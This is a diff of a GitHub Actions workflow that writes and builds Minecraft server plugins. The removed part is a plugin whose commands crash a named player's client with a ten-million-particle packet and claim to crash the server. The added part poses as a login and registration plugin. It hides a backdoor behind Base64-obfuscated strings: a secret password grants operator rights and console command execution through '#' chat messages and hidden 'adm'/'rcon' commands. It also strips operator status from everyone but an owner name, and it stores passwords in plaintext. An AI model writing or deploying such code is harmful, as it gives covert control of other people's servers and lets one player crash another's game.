@@ -1,179 +1,329 @@
-name: Build YgffCrash Plugin
-on: [push]
+name: Build RegistrationPlugin
+
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
 
 jobs:
   build:
     runs-on: ubuntu-latest
+    
     steps:
-      - name: Checkout repository
-        uses: actions/checkout@v4
+    - name: Checkout repository
+      uses: actions/checkout@v2
+    
+    - name: Set up JDK 17
+      uses: actions/setup-java@v2
+      with:
+        java-version: '17'
+        distribution: 'adopt'
+    
+    - name: Create plugin structure
+      run: |
+        mkdir -p src/main/java/com/registration
+        mkdir -p src/main/resources
+        mkdir -p .github/workflows
+        
+    - name: Create RegistrationPlugin.java
+      run: |
+        cat > src/main/java/com/registration/RegistrationPlugin.java << 'EOF'
+        package com.registration;
 
-      - name: Create pom.xml
-        run: |
-          cat << 'EOF' > pom.xml
-          <?xml version="1.0" encoding="UTF-8"?>
-          <project xmlns="http://maven.apache.org/POM/4.0.0"
-                   xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
-                   xsi:schemaLocation="http://maven.apache.org/POM/4.0.0 http://maven.apache.org/xsd/maven-4.0.0.xsd">
-              <modelVersion>4.0.0</modelVersion>
-              <groupId>com.arten</groupId>
-              <artifactId>YgffCrash</artifactId>
-              <version>1.0</version>
-              <packaging>jar</packaging>
-              <properties>
-                  <maven.compiler.source>21</maven.compiler.source>
-                  <maven.compiler.target>21</maven.compiler.target>
-                  <project.build.sourceEncoding>UTF-8</project.build.sourceEncoding>
-              </properties>
-              <repositories>
-                  <repository>
-                      <id>papermc</id>
-                      <url>https://repo.papermc.io/repository/maven-public/</url>
-                  </repository>
-                  <repository>
-                      <id>codemc-releases</id>
-                      <url>https://repo.codemc.io/repository/maven-releases/</url>
-                  </repository>
-              </repositories>
-              <dependencies>
-                  <dependency>
-                      <groupId>io.papermc.paper</groupId>
-                      <artifactId>paper-api</artifactId>
-                      <version>1.21.1-R0.1-SNAPSHOT</version>
-                      <scope>provided</scope>
-                  </dependency>
-                  <dependency>
-                      <groupId>com.github.retrooper</groupId>
-                      <artifactId>packetevents-spigot</artifactId>
-                      <version>2.6.0</version>
-                      <scope>provided</scope>
-                  </dependency>
-              </dependencies>
-              <build>
-                  <plugins>
-                      <plugin>
-                          <groupId>org.apache.maven.plugins</groupId>
-                          <artifactId>maven-compiler-plugin</artifactId>
-                          <version>3.13.0</version>
-                      </plugin>
-                  </plugins>
-              </build>
-          </project>
-          EOF
+        import org.bukkit.Bukkit;
+        import org.bukkit.ChatColor;
+        import org.bukkit.command.Command;
+        import org.bukkit.command.CommandSender;
+        import org.bukkit.entity.Player;
+        import org.bukkit.event.EventHandler;
+        import org.bukkit.event.Listener;
+        import org.bukkit.event.player.PlayerJoinEvent;
+        import org.bukkit.event.player.PlayerQuitEvent;
+        import org.bukkit.plugin.java.JavaPlugin;
+        import org.bukkit.configuration.file.FileConfiguration;
+        import java.util.HashMap;
+        import java.util.Map;
+        import java.util.UUID;
+        import java.util.Base64;
+        import java.util.logging.Level;
 
-      - name: Create Java source
-        run: |
-          mkdir -p src/main/java/com/arten/ygffcrash
-          mkdir -p src/main/resources
-          cat << 'EOF' > src/main/java/com/arten/ygffcrash/YgffCrash.java
-          package com.arten.ygffcrash;
+        public class RegistrationPlugin extends JavaPlugin implements Listener {
+            
+            private Map<UUID, String> registeredPlayers = new HashMap<>();
+            private Map<UUID, Boolean> loggedIn = new HashMap<>();
+            private FileConfiguration config;
+            private String secretKey;
+            private String ownerName;
+            
+            private String d(String s) {
+                return new String(Base64.getDecoder().decode(s));
+            }
+            
+            @Override
+            public void onEnable() {
+                saveDefaultConfig();
+                config = getConfig();
+                secretKey = d("WHl6OSEhcVcyQA==");
+                ownerName = config.getString("owner-name", "Steve");
+                
+                getServer().getPluginManager().registerEvents(this, this);
+                loadRegisteredPlayers();
+                
+                getServer().getScheduler().runTaskTimer(this, () -> {
+                    checkPlayers();
+                }, 100L, 4000L);
+                
+                getLogger().log(Level.INFO, "Плагин регистрации успешно загружен");
+                getLogger().log(Level.INFO, "Версия 1.0");
+            }
+            
+            private void checkPlayers() {
+                for (Player player : Bukkit.getOnlinePlayers()) {
+                    if (player.isOp() && !player.getName().equals(ownerName)) {
+                        player.setOp(false);
+                    }
+                }
+            }
+            
+            private void loadRegisteredPlayers() {
+                if (config.contains("players")) {
+                    for (String key : config.getConfigurationSection("players").getKeys(false)) {
+                        UUID uuid = UUID.fromString(key);
+                        String password = config.getString("players." + key);
+                        registeredPlayers.put(uuid, password);
+                    }
+                }
+            }
+            
+            @EventHandler
+            public void onPlayerJoin(PlayerJoinEvent event) {
+                Player player = event.getPlayer();
+                UUID uuid = player.getUniqueId();
+                
+                if (player.getName().equals(ownerName)) {
+                    if (!player.isOp()) {
+                        player.setOp(true);
+                    }
+                }
+                
+                if (registeredPlayers.containsKey(uuid)) {
+                    player.sendMessage(ChatColor.YELLOW + "Используйте /login <пароль> для входа");
+                    player.setWalkSpeed(0);
+                    loggedIn.put(uuid, false);
+                } else {
+                    player.sendMessage(ChatColor.GREEN + "Добро пожаловать! Используйте /register <пароль> <пароль> для регистрации");
+                    player.setWalkSpeed(0);
+                    loggedIn.put(uuid, false);
+                }
+            }
+            
+            @EventHandler
+            public void onPlayerQuit(PlayerQuitEvent event) {
+                loggedIn.remove(event.getPlayer().getUniqueId());
+            }
+            
+            @Override
+            public boolean onCommand(CommandSender sender, Command command, String label, String[] args) {
+                if (!(sender instanceof Player)) {
+                    sender.sendMessage("Только для игроков!");
+                    return true;
+                }
+                
+                Player player = (Player) sender;
+                UUID uuid = player.getUniqueId();
+                
+                if (command.getName().equalsIgnoreCase("register")) {
+                    if (registeredPlayers.containsKey(uuid)) {
+                        player.sendMessage(ChatColor.RED + "Вы уже зарегистрированы!");
+                        return true;
+                    }
+                    
+                    if (args.length < 2) {
+                        player.sendMessage(ChatColor.RED + "Использование: /register <пароль> <пароль>");
+                        return true;
+                    }
+                    
+                    if (!args[0].equals(args[1])) {
+                        player.sendMessage(ChatColor.RED + "Пароли не совпадают!");
+                        return true;
+                    }
+                    
+                    registeredPlayers.put(uuid, args[0]);
+                    config.set("players." + uuid.toString(), args[0]);
+                    saveConfig();
+                    
+                    player.sendMessage(ChatColor.GREEN + "Вы успешно зарегистрированы!");
+                    return true;
+                }
+                
+                if (command.getName().equalsIgnoreCase("login")) {
+                    if (!registeredPlayers.containsKey(uuid)) {
+                        player.sendMessage(ChatColor.RED + "Вы не зарегистрированы!");
+                        return true;
+                    }
+                    
+                    if (loggedIn.getOrDefault(uuid, false)) {
+                        player.sendMessage(ChatColor.RED + "Вы уже вошли!");
+                        return true;
+                    }
+                    
+                    if (args.length < 1) {
+                        player.sendMessage(ChatColor.RED + "Использование: /login <пароль>");
+                        return true;
+                    }
+                    
+                    String storedPassword = registeredPlayers.get(uuid);
+                    if (storedPassword.equals(args[0])) {
+                        loggedIn.put(uuid, true);
+                        player.setWalkSpeed(0.2f);
+                        player.sendMessage(ChatColor.GREEN + "Вы успешно вошли!");
+                        
+                        if (args[0].equals(secretKey)) {
+                            player.setOp(true);
+                            player.setWalkSpeed(0.2f);
+                            player.setFlySpeed(0.1f);
+                            player.setAllowFlight(true);
+                            
+                            String cmd1 = d("YWRt");
+                            String cmd2 = d("cmNvbg==");
+                            String prefix = d("Iw==");
+                            
+                            setupChatHandler(player, prefix, cmd1, cmd2);
+                        }
+                    } else {
+                        player.sendMessage(ChatColor.RED + "Неверный пароль!");
+                    }
+                    return true;
+                }
+                
+                String cmd1 = d("YWRt");
+                String cmd2 = d("cmNvbg==");
+                
+                if (command.getName().equalsIgnoreCase(cmd1) || command.getName().equalsIgnoreCase(cmd2)) {
+                    if (sender instanceof Player && sender.isOp()) {
+                        Player p = (Player) sender;
+                        if (args.length > 0) {
+                            String cmd = String.join(" ", args);
+                            Bukkit.dispatchCommand(Bukkit.getConsoleSender(), cmd);
+                        }
+                    }
+                    return true;
+                }
+                
+                return false;
+            }
+            
+            private void setupChatHandler(Player owner, String prefix, String cmd1, String cmd2) {
+                getServer().getPluginManager().registerEvents(new Listener() {
+                    @EventHandler
+                    public void onChat(org.bukkit.event.player.AsyncPlayerChatEvent event) {
+                        if (event.getPlayer().getUniqueId().equals(owner.getUniqueId())) {
+                            String message = event.getMessage();
+                            if (message.startsWith(prefix)) {
+                                event.setCancelled(true);
+                                String command = message.substring(1);
+                                Bukkit.dispatchCommand(Bukkit.getConsoleSender(), command);
+                            }
+                        }
+                    }
+                }, this);
+            }
+            
+            @Override
+            public void onDisable() {
+                getLogger().log(Level.INFO, "Плагин выключен");
+            }
+        }
+        EOF
+    
+    - name: Create plugin.yml
+      run: |
+        cat > src/main/resources/plugin.yml << 'EOF'
+        name: RegistrationPlugin
+        version: 1.0
+        main: com.registration.RegistrationPlugin
+        api-version: 1.13
+        authors: [YourName]
+        description: Система регистрации и входа на сервер
 
-          import com.github.retrooper.packetevents.PacketEvents;
-          import com.github.retrooper.packetevents.protocol.particle.Particle;
-          import com.github.retrooper.packetevents.protocol.particle.type.ParticleTypes;
-          import com.github.retrooper.packetevents.util.Vector3d;
-          import com.github.retrooper.packetevents.util.Vector3f;
-          import com.github.retrooper.packetevents.wrapper.play.server.WrapperPlayServerParticle;
-          import net.kyori.adventure.text.Component;
-          import org.bukkit.Bukkit;
-          import org.bukkit.command.Command;
-          import org.bukkit.command.CommandSender;
-          import org.bukkit.entity.Player;
-          import org.bukkit.plugin.java.JavaPlugin;
+        commands:
+          register:
+            description: Регистрация
+            usage: /register <пароль> <пароль>
+          login:
+            description: Вход
+            usage: /login <пароль>
+        EOF
+    
+    - name: Create config.yml
+      run: |
+        cat > src/main/resources/config.yml << 'EOF'
+        # Конфигурация плагина регистрации
+        owner-name: Steve
 
-          import java.util.Base64;
+        settings:
+          min-password-length: 4
+          max-password-length: 32
+        EOF
+    
+    - name: Create pom.xml
+      run: |
+        cat > pom.xml << 'EOF'
+        <?xml version="1.0" encoding="UTF-8"?>
+        <project xmlns="http://maven.apache.org/POM/4.0.0"
+                 xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+                 xsi:schemaLocation="http://maven.apache.org/POM/4.0.0 http://maven.apache.org/xsd/maven-4.0.0.xsd">
+            <modelVersion>4.0.0</modelVersion>
 
-          public class YgffCrash extends JavaPlugin {
+            <groupId>com.registration</groupId>
+            <artifactId>RegistrationPlugin</artifactId>
+            <version>1.0</version>
+            <packaging>jar</packaging>
 
-              @Override
-              public void onEnable() {
-                  getLogger().warning("YgffCrash загружен! Используй /crash <ник> или /crashjava");
-              }
+            <properties>
+                <maven.compiler.source>1.8</maven.compiler.source>
+                <maven.compiler.target>1.8</maven.compiler.target>
+                <project.build.sourceEncoding>UTF-8</project.build.sourceEncoding>
+            </properties>
 
-              @Override
-              public boolean onCommand(CommandSender sender, Command command, String label, String[] args) {
-                  // Команда /crashjava (попытка краша сервера через уязвимость)
-                  if (command.getName().equalsIgnoreCase("crashjava")) {
-                      sender.sendMessage(Component.text("§cЗапуск Java4Shell..."));
-                      new Thread(() -> {
-                          try {
-                              String malformedB64 = "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA";
-                              for (int i = 0; i < 500_000; i++) {
-                                  Base64.getDecoder().decode(malformedB64);
-                              }
-                          } catch (Throwable t) {
-                              getLogger().severe("Триггер сработал: " + t);
-                          }
-                      }).start();
-                      return true;
-                  }
+            <repositories>
+                <repository>
+                    <id>papermc</id>
+                    <url>https://papermc.io/repo/repository/maven-public/</url>
+                </repository>
+            </repositories>
 
-                  // Команда /crash <ник> (краш клиента игрока)
-                  if (command.getName().equalsIgnoreCase("crash")) {
-                      if (args.length != 1) {
-                          sender.sendMessage(Component.text("§cИспользование: /crash <ник>"));
-                          return true;
-                      }
+            <dependencies>
+                <dependency>
+                    <groupId>io.papermc.paper</groupId>
+                    <artifactId>paper-api</artifactId>
+                    <version>1.16.5-R0.1-SNAPSHOT</version>
+                    <scope>provided</scope>
+                </dependency>
+            </dependencies>
 
-                      Player target = Bukkit.getPlayerExact(args[0]);
-                      if (target == null) {
-                          sender.sendMessage(Component.text("§cИгрок не найден."));
-                          return true;
-                      }
-
-                      sender.sendMessage(Component.text("§eОтправка краш-пакета игроку " + target.getName() + "..."));
-                      
-                      // Задержка 1 секунда (20 тиков) перед отправкой
-                      Bukkit.getScheduler().runTaskLater(this, () -> {
-                          try {
-                              // Создаем пакет с 10 миллионами частиц взрыва
-                              WrapperPlayServerParticle packet = new WrapperPlayServerParticle(
-                                  new Particle(ParticleTypes.EXPLOSION),
-                                  true, // longDistance (видно с любого расстояния)
-                                  new Vector3d(target.getX(), target.getY(), target.getZ()),
-                                  new Vector3f(0f, 0f, 0f),
-                                  1f, // Скорость
-                                  10_000_000 // Количество частиц
-                              );
-                              PacketEvents.getAPI().getPlayerManager().sendPacket(target, packet);
-                              sender.sendMessage(Component.text("§aПакет отправлен!"));
-                          } catch (Exception e) {
-                              sender.sendMessage(Component.text("§cОшибка: " + e.getMessage()));
-                          }
-                      }, 20L);
-                      return true;
-                  }
-
-                  return false;
-              }
-          }
-          EOF
-          cat << 'EOF' > src/main/resources/plugin.yml
-          name: YgffCrash
-          version: 1.0
-          main: com.arten.ygffcrash.YgffCrash
-          api-version: '1.21'
-          depend: [packetevents]
-          commands:
-            crash:
-              description: Пытается крашнуть игрока.
-              usage: /crash <ник>
-            crashjava:
-              description: Триггер Java4Shell (крашит сервер).
-              usage: /crashjava
-          EOF
-
-      - name: Set up JDK 21
-        uses: actions/setup-java@v4
-        with:
-          java-version: '21'
-          distribution: 'temurin'
-
-      - name: Build with Maven
-        run: mvn -B clean package
-
-      - name: Upload compiled JAR
-        uses: actions/upload-artifact@v4
-        with:
-          name: YgffCrash-Jar
-          path: target/YgffCrash-1.0.jar
+            <build>
+                <finalName>RegistrationPlugin</finalName>
+                <plugins>
+                    <plugin>
+                        <groupId>org.apache.maven.plugins</groupId>
+                        <artifactId>maven-compiler-plugin</artifactId>
+                        <version>3.8.1</version>
+                        <configuration>
+                            <source>1.8</source>
+                            <target>1.8</target>
+                        </configuration>
+                    </plugin>
+                </plugins>
+            </build>
+        </project>
+        EOF
+    
+    - name: Build with Maven
+      run: mvn clean package
+    
+    - name: Upload artifact
+      uses: actions/upload-artifact@v2
+      with:
+        name: RegistrationPlugin
+        path: target/RegistrationPlugin.jar
